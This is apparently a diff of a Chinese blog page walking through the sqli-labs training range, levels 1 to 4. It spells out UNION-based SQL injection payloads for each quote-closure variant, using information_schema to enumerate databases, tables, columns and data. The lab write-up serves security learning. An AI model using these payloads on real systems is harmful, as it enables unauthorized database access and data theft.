@@ -94,7 +94,7 @@
         <span class="post-meta-item-icon">
             <i class="ri-quill-pen-line"></i>
             <span class="post-meta-item-text"> 字数统计:</span>
-            <span class="post-count">1.1k</span>
+            <span class="post-count">1.5k</span>
         </span>
     </span>
 
@@ -103,7 +103,7 @@
         <span class="post-meta-item-icon">
             <i class="ri-book-open-line"></i>
             <span class="post-meta-item-text"> 阅读时长≈</span>
-            <span class="post-count">4 分钟</span>
+            <span class="post-count">6 分钟</span>
         </span>
     </span>
 </div>
@@ -132,7 +132,7 @@
         <h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>&emsp;&emsp;sqlilabs靶场是一个学习SQL注入漏洞的靶场，想使用需提前在小皮软件上配置，配置过程不多赘述了。前几关的说明可能会比较详细点，以后会再简略点。</p>
 <span id="more"></span>
 
-<h1 id="Less-1"><a href="#Less-1" class="headerlink" title="Less 1"></a>Less 1</h1><p>&emsp;&emsp;首先打开sqlilabs靶场，进入第一关。</p>
+<h1 id="Less-1（字符型注入）"><a href="#Less-1（字符型注入）" class="headerlink" title="Less 1（字符型注入）"></a>Less 1（字符型注入）</h1><p>&emsp;&emsp;首先打开sqlilabs靶场，进入第一关。</p>
 <p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.1.png" alt="图片"></p>
 <p>&emsp;&emsp;这一关是 get 类型的注入，因此在上方地址栏加上 <code>?id=1</code>,发现有回显如下：</p>
 <p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.2.png" alt="图片"></p>
@@ -140,7 +140,7 @@
 <ul>
 <li>&emsp; <code> -- aaa</code> 的目的是把后面的内容注释了。aaa可随意换成别的，目的是防止 <code>--</code> 后的空格被忽略</li>
 </ul>
-<p>&emsp;&emsp;尝试用单引号闭合前面，即在 <code>?id=1</code> 后加一个 <code>&#39;</code>,完整语句为初始 URL 加上 <code>?id=1&#39; and 1=1 -- aaa</code> ，发现回显和前面相同（因为1&#x3D;1是对的），按理说输入后加入了这么多句子应该报错才对，页面却没有</p>
+<p>&emsp;&emsp;猜想是字符型sql注入，故尝试用单引号闭合前面，即在 <code>?id=1</code> 后加一个 <code>&#39;</code>,完整语句为初始 URL 加上 <code>?id=1&#39; and 1=1 -- aaa</code> ，发现回显和前面相同（因为1&#x3D;1是对的），按理说输入后加入了这么多句子应该报错才对，页面却没有</p>
 <p>&emsp;&emsp;尝试输入<code>?id=1&#39; and 1=2 -- aaa</code>，回显如下：</p>
 <p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.3.png" alt="图片"></p>
 <p>&emsp;&emsp;发现页面异常，说明后端把我们的语句 <code>?id=1&#39; and 1=2 -- aaa</code> 当做代码拼接进了sql语句里，并且成功执行了（因为1&#x3D;2是错的），说明后端就是用单引号闭合的，且存在sql漏洞。</p>
@@ -156,19 +156,19 @@
 <ul>
 <li><strong>查数据库名:</strong> <code>?id=-1&#39; union select 11,database(),33 -- aaa</code></li>
 </ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.6.png" alt="图片"></p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.6.png" alt="查数据库名"></p>
 <ul>
 <li><strong>查表名:</strong> <code>?id=-1&#39; union select 11,table_name,33 from information_schema.tables where table_schema=&#39;security&#39; -- aaa</code></li>
 </ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.7.png" alt="图片"></p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.7.png" alt="查表名"></p>
 <ul>
 <li><strong>查列名:</strong> <code>?id=-1&#39; union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name =&#39;emails&#39; -- aaa</code><strong>查列名:</strong></li>
 </ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.8.png" alt="图片"></p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.8.png" alt="查列名"></p>
 <ul>
 <li><strong>查数据:</strong><code>?id=-1&#39; union select 11,id,33 from emails -- aaa</code></li>
 </ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.9.png" alt="图片"></p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.9.png" alt="查数据"></p>
 <p>&emsp;</p>
 <ul>
 <li><strong>&#x26a0; 以上是最基本的查询语法，之后基本是在他们的基础上进行各种变形。</strong></li>
@@ -184,7 +184,59 @@
 <p><code>LIMIT 0, 1</code>：从第 0 行（即第一行）开始，返回 1 行数据。<br><code>LIMIT 1, 1</code>：从第 1 行（即第二行）开始，返回 1 行数据。<br><code>LIMIT 5, 10</code>：跳过前 5 行，从第 6 行开始，返回 10 行数据。</p>
 <p>&emsp;&emsp;如查列名： <code>?id=10&#39; union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name=&#39;emails&#39; limit 0,1 -- aaa</code></p>
 <hr>
-<h2 id="Less-2"><a href="#Less-2" class="headerlink" title="Less 2"></a>Less 2</h2>
+<h1 id="Less-2（数字型注入）"><a href="#Less-2（数字型注入）" class="headerlink" title="Less 2（数字型注入）"></a>Less 2（数字型注入）</h1><p>&emsp;&emsp;第二关和第一关的方法相同，只是后端把输入的内容当成数字拼接，只要在查询语句中去掉用于闭合的单引号 <code>&#39;</code>即可。此处仅展示查数据库名。</p>
+<ul>
+<li><strong>查数据库名:</strong> <code>?id=-1 union select 11,database(),33 -- aaa</code></li>
+</ul>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/2.png" alt="查数据库名"></p>
+<ul>
+<li><strong>查表名:</strong> <code>?id=-1 union select 11,table_name,33 from information_schema.tables where table_schema=&#39;security&#39; -- aaa</code></li>
+</ul>
+<p>&emsp;</p>
+<ul>
+<li><strong>查列名:</strong> <code>?id=-1 union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name =&#39;emails&#39; -- aaa</code><strong>查列名:</strong></li>
+</ul>
+<p>&emsp;</p>
+<ul>
+<li><strong>查数据:</strong><code>?id=-1 union select 11,id,33 from emails -- aaa</code></li>
+</ul>
+<hr>
+<h1 id="Less3"><a href="#Less3" class="headerlink" title="Less3"></a>Less3</h1><p>&emsp;&emsp;第三关的的方法也和第一关一样，只是闭合方式变成了 <code>（&#39;&#39;）</code> ,故只需在查询语句中将原来闭合的单引号改成 <code>&#39;)</code> 即可。此处仅展示查数据库名。</p>
+<ul>
+<li><strong>查数据库名:</strong> <code>?id=-1&#39;) union select 11,database(),33 -- aaa</code></li>
+</ul>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/3.png" alt="查数据库名"></p>
+<ul>
+<li><strong>查表名:</strong> <code>?id=-1&#39;) union select 11,table_name,33 from information_schema.tables where table_schema=&#39;security&#39; -- aaa</code></li>
+</ul>
+<p>&emsp;</p>
+<ul>
+<li><strong>查列名:</strong> <code>?id=-1&#39;) union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name =&#39;emails&#39; -- aaa</code><strong>查列名:</strong></li>
+</ul>
+<p>&emsp;</p>
+<ul>
+<li><strong>查数据:</strong><code>?id=-1&#39;) union select 11,id,33 from emails -- aaa</code></li>
+</ul>
+<hr>
+<h1 id="Less4"><a href="#Less4" class="headerlink" title="Less4"></a>Less4</h1><p>&emsp;&emsp;第四关的的方法也和第一关一样，只是闭合方式变成了 <code>（&quot;&quot;）</code> ,故只需在查询语句中将原来闭合的单引号改成 <code>&quot;)</code> 即可。此处仅展示查数据库名。</p>
+<ul>
+<li><strong>查数据库名:</strong> <code>?id=-1&quot;) union select 11,database(),33 -- aaa</code></li>
+</ul>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/4.png" alt="查数据库名"></p>
+<ul>
+<li><strong>查表名:</strong> <code>?id=-1&quot;) union select 11,table_name,33 from information_schema.tables where table_schema=&#39;security&#39; -- aaa</code></li>
+</ul>
+<p>&emsp;</p>
+<ul>
+<li><strong>查列名:</strong> <code>?id=-1&quot;) union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name =&#39;emails&#39; -- aaa</code><strong>查列名:</strong></li>
+</ul>
+<p>&emsp;</p>
+<ul>
+<li><strong>查数据:</strong><code>?id=-1&quot;) union select 11,id,33 from emails -- aaa</code></li>
+</ul>
+<hr>
+<p>Less1-4 主要是让我们对最基本的sql注入方法和原理有一个简单认识，之后的关卡还会有其他变化。</p>
+
       
 
       <!-- reward -->
@@ -250,7 +302,7 @@
 
       
       
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%9D%B6%E5%9C%BA%EF%BC%8Csqlilabs%EF%BC%8Csql/" rel="tag">靶场，sqlilabs，sql</a></li></ul>
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/sql/" rel="tag">sql</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/sqlilabs/" rel="tag">sqlilabs</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%9D%B6%E5%9C%BA/" rel="tag">靶场</a></li></ul>
 
     </footer>
   </div>
